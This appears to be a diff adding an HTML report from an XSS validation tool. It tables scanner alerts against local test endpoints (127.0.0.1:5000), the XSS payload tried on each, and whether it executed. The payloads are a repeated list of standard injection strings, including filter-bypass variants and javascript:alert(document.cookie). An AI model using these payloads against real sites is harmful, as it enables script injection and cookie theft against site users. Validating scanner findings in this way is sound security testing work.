@@ -1,0 +1,1128 @@
+
+    <html>
+    <head>
+        <title>XSS Validator Report</title>
+        <style>
+            body { font-family: Arial, sans-serif; margin: 20px; }
+            table { border-collapse: collapse; width: 100%; }
+            th, td { border: 1px solid #ddd; padding: 8px; text-align: left; word-break: break-all; }
+            th { background-color: #f2f2f2; }
+            code { background-color: #f4f4f4; padding: 2px 5px; border-radius: 3px; font-family: monospace; }
+        </style>
+    </head>
+    <body>
+        <h2>Validation Results</h2>
+        <table>
+            <tr>
+                <th>Alert Name</th><th>Risk</th><th>Classification</th><th>Score</th>
+                <th>Method</th><th>URL</th><th>Parameter</th><th>Payload</th><th>Executed</th>
+            </tr>
+    
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;svg onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;body onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;iframe src=javascript:alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&#x27;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&quot; onmouseover=alert(1) x=&quot;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&#x27; onmouseover=alert(1) x=&#x27;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;/textarea&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;/title&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;/style&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;svg/onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;details open ontoggle=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;marquee onstart=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>javascript:alert(1)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>javascript:alert(document.cookie)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;ScRiPt&gt;alert(1)&lt;/sCriPt&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;script&gt;alert&amp;#40;1&amp;#41;&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&lt;img src=x onerror=&amp;#97;lert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&quot;&gt;&lt;svg&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/svg&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>name</td><td><code>&#x27;&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;svg onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;body onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;iframe src=javascript:alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&#x27;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&quot; onmouseover=alert(1) x=&quot;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&#x27; onmouseover=alert(1) x=&#x27;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;/textarea&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;/title&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;/style&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;svg/onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;details open ontoggle=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;marquee onstart=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>javascript:alert(1)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>javascript:alert(document.cookie)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;ScRiPt&gt;alert(1)&lt;/sCriPt&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;script&gt;alert&amp;#40;1&amp;#41;&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&lt;img src=x onerror=&amp;#97;lert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&quot;&gt;&lt;svg&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/svg&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/body/get/vuln?name=%3Cscript%3Ealert(5397)%3C/script%3E</td>
+                <td>name</td><td><code>&#x27;&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;svg onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;body onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;iframe src=javascript:alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&#x27;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&quot; onmouseover=alert(1) x=&quot;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&#x27; onmouseover=alert(1) x=&#x27;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;/textarea&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;/title&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;/style&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;svg/onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;details open ontoggle=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;marquee onstart=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>javascript:alert(1)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>javascript:alert(document.cookie)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;ScRiPt&gt;alert(1)&lt;/sCriPt&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;script&gt;alert&amp;#40;1&amp;#41;&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&lt;img src=x onerror=&amp;#97;lert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&quot;&gt;&lt;svg&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/svg&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (DOM Based)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3Cimg%20src=%22random.gif%22%20onerror=alert(5397)%3E</td>
+                <td>val</td><td><code>&#x27;&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&lt;svg onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&lt;body onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&lt;iframe src=javascript:alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&#x27;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&quot; onmouseover=alert(1) x=&quot;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&#x27; onmouseover=alert(1) x=&#x27;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/attr/get/vuln?q=%22%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E</td>
+                <td>q</td><td><code>&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
